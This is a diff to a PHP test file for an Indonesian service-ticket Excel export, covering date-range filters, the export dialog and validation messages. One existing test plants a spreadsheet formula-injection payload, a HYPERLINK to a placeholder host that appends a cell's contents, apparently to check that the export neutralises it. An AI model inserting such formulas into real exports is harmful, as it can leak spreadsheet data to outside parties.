@@ -59,14 +59,20 @@ class EksporRingkasanTest extends TestCase
         return $rows;
     }
 
+    /** Alamat ekspor; rentang bawaan hari ini (layanan() mencatat satu jam lalu, jadi mulai dari kemarin). */
+    private function ekspor(array $filter = []): string
+    {
+        return '/layanan/ekspor?'.http_build_query(['dari' => today()->subDay()->toDateString(), 'sampai' => today()->toDateString(), ...$filter]);
+    }
+
     public function test_petugas_dan_pimpinan_bisa_ekspor_tanpa_email_dan_telepon(): void
     {
         $klaim = $this->layanan('pic.klm1', 1, 'rahasia1@contoh.id');
         $polis = $this->layanan('pic.pms1', 2, 'rahasia2@contoh.id');
 
         foreach (['petugas1', 'pimpinan'] as $u) {
-            $res = $this->actingAs($this->akun($u))->get('/layanan/ekspor')->assertOk();
-            $this->assertMatchesRegularExpression('/daftar_layanan_\d{8}_\d{4}\.xlsx/', $res->headers->get('content-disposition'));
+            $res = $this->actingAs($this->akun($u))->get($this->ekspor())->assertOk();
+            $this->assertStringContainsString('daftar_layanan_'.today()->subDay()->format('Ymd').'_'.today()->format('Ymd').'.xlsx', $res->headers->get('content-disposition'));
             $rows = $this->baris($res);
 
             $this->assertSame(['Nomor Layanan', 'Tanggal Diterima', 'Nama Konsumen', 'Kanal', 'Kategori', 'Jenis', 'Bentuk', 'Divisi Tujuan', 'PIC', 'Status', 'Tenggat', 'Tanggal Selesai', 'Metode Penyampaian Hasil'], $rows[0]);
@@ -87,20 +93,65 @@ class EksporRingkasanTest extends TestCase
         $nomor = fn ($res) => array_column(array_slice($this->baris($res), 1), 0);
 
         $this->actingAs($this->akun('petugas1'));
-        $this->assertEqualsCanonicalizing([$klaim->nomor, $langsung->nomor], $nomor($this->get('/layanan/ekspor?kategori=1')));
-        $this->assertSame([$langsung->nomor], $nomor($this->get('/layanan/ekspor?status=SELESAI')));
-        $this->assertSame([$polis->nomor], $nomor($this->get('/layanan/ekspor?q='.$polis->nomor)));
-        $this->assertSame('Telepon', $this->baris($this->get('/layanan/ekspor?status=SELESAI'))[1][12]);
+        $this->assertEqualsCanonicalizing([$klaim->nomor, $langsung->nomor], $nomor($this->get($this->ekspor(['kategori' => 1]))));
+        $this->assertSame([$langsung->nomor], $nomor($this->get($this->ekspor(['status' => 'SELESAI']))));
+        $this->assertSame([$polis->nomor], $nomor($this->get($this->ekspor(['q' => $polis->nomor]))));
+        $this->assertSame('Telepon', $this->baris($this->get($this->ekspor(['status' => 'SELESAI'])))[1][12]);
 
-        $this->assertSame([$klaim->nomor], $nomor($this->actingAs($this->akun('pic.klm1'))->get('/layanan/ekspor')));
-        $this->actingAs($this->akun('admin'))->get('/layanan/ekspor')->assertForbidden();
+        $this->assertSame([$klaim->nomor], $nomor($this->actingAs($this->akun('pic.klm1'))->get($this->ekspor())));
+        $this->actingAs($this->akun('admin'))->get($this->ekspor())->assertForbidden();
     }
 
-    public function test_tombol_ekspor_membawa_filter_aktif(): void
+    public function test_dialog_ekspor_membawa_filter_aktif_dan_pilihan_cepat(): void
     {
+        $this->travelTo('2026-12-31 10:00:00');
         $this->actingAs($this->akun('petugas1'))->get('/layanan?kategori=1&status=PROSES')
-            ->assertSee(route('layanan.ekspor', ['kategori' => 1, 'status' => 'PROSES']))->assertSee('Ekspor Excel');
-        $this->actingAs($this->akun('admin'))->get('/layanan')->assertDontSee('Ekspor Excel');
+            ->assertSeeInOrder(['Ekspor Excel', 'id="dialog-ekspor"', 'role="dialog"', 'aria-modal="true"',
+                'action="'.route('layanan.ekspor').'"', 'name="status" value="PROSES"', 'name="kategori" value="1"', 'Ekspor Daftar Layanan',
+                'data-dari="2026-12-31" data-sampai="2026-12-31"', 'Hari Ini',
+                'data-dari="2026-12-30" data-sampai="2026-12-30"', 'Kemarin',
+                'data-dari="2026-11-30" data-sampai="2026-12-31"', '1 Bulan Terakhir',
+                'data-dari="2026-09-30" data-sampai="2026-12-31"', '3 Bulan Terakhir',
+                'data-dari="2026-06-30" data-sampai="2026-12-31"', '6 Bulan Terakhir',
+                'data-dari="2025-12-31" data-sampai="2026-12-31"', '1 Tahun Terakhir',
+                'name="dari" value="2026-11-30"', 'name="sampai" value="2026-12-31"', 'Unduh Excel'], false);
+
+        $this->get('/layanan?dari=2026-10-01&sampai=2026-10-15')
+            ->assertSeeInOrder(['id="dialog-ekspor"', 'name="dari" value="2026-10-01"', 'name="sampai" value="2026-10-15"'], false);
+        $this->get('/layanan?dari=2026-10-01')
+            ->assertSeeInOrder(['id="dialog-ekspor"', 'name="dari" value="2026-10-01"', 'name="sampai" value="2026-12-31"'], false);
+
+        $this->actingAs($this->akun('admin'))->get('/layanan')->assertDontSee('Ekspor Excel')->assertDontSee('dialog-ekspor');
+    }
+
+    public function test_ekspor_menolak_rentang_tidak_lengkap_atau_terbalik(): void
+    {
+        $this->layanan('pic.klm1', 1, 'a@contoh.id');
+        $this->actingAs($this->akun('petugas1'))->from('/layanan?kategori=1');
+        $hari = fn (int $n) => today()->addDays($n)->toDateString();
+
+        $this->get('/layanan/ekspor')->assertRedirect('/layanan?kategori=1')->assertSessionHasErrors(['dari', 'sampai']);
+        $this->get($this->ekspor(['dari' => $hari(0), 'sampai' => $hari(-1)]))->assertSessionHasErrors(['dari' => 'Tanggal awal tidak boleh setelah tanggal akhir.']);
+        $this->get($this->ekspor(['sampai' => $hari(1)]))->assertSessionHasErrors(['sampai' => 'Tanggal akhir tidak boleh setelah hari ini.']);
+        $this->get($this->ekspor(['dari' => 'kemarin']))->assertSessionHasErrors('dari');
+    }
+
+    public function test_ekspor_hanya_memuat_rentang_dan_rentang_kosong_tidak_mengunduh(): void
+    {
+        $this->travelTo('2026-12-31 10:00:00');
+        $this->layanan('pic.klm1', 1, 'a@contoh.id', ['diterima_pada' => '2026-11-09 23:59:00']);
+        $awal = $this->layanan('pic.klm1', 1, 'b@contoh.id', ['diterima_pada' => '2026-11-10 00:00:00']);
+        $akhir = $this->layanan('pic.klm1', 1, 'c@contoh.id', ['diterima_pada' => '2026-11-12 23:59:00']);
+        $this->layanan('pic.klm1', 1, 'd@contoh.id', ['diterima_pada' => '2026-11-13 00:00:00']);
+        $this->actingAs($this->akun('petugas1'));
+
+        $baris = $this->baris($this->get('/layanan/ekspor?dari=2026-11-10&sampai=2026-11-12')->assertOk());
+        $this->assertSame([$akhir->nomor, $awal->nomor], array_column(array_slice($baris, 1), 0));
+
+        // Tanpa header Referer, back() akan mengarah ke unduhan di atas.
+        $this->get('/layanan/ekspor?kategori=1&dari=2026-01-01&sampai=2026-01-31')
+            ->assertRedirect('/layanan?kategori=1')->assertHeaderMissing('content-disposition')
+            ->assertSessionHas('pesan', 'Tidak ada layanan pada rentang tanggal yang dipilih.');
     }
 
     public function test_ringkasan_berisi_semua_bagian(): void
@@ -140,7 +191,7 @@ class EksporRingkasanTest extends TestCase
         $l = $this->layanan('pic.klm1', 1, 'f@contoh.id');
         $l->konsumen->update(['nama' => '=HYPERLINK("https://contoh.invalid/?"&C2,"Buka")']);
 
-        $res = $this->actingAs($this->akun('petugas1'))->get('/layanan/ekspor')->assertOk();
+        $res = $this->actingAs($this->akun('petugas1'))->get($this->ekspor())->assertOk();
         $zip = new \ZipArchive;
         $zip->open($res->baseResponse->getFile()->getPathname());
         $sheet = $zip->getFromName('xl/worksheets/sheet1.xml');
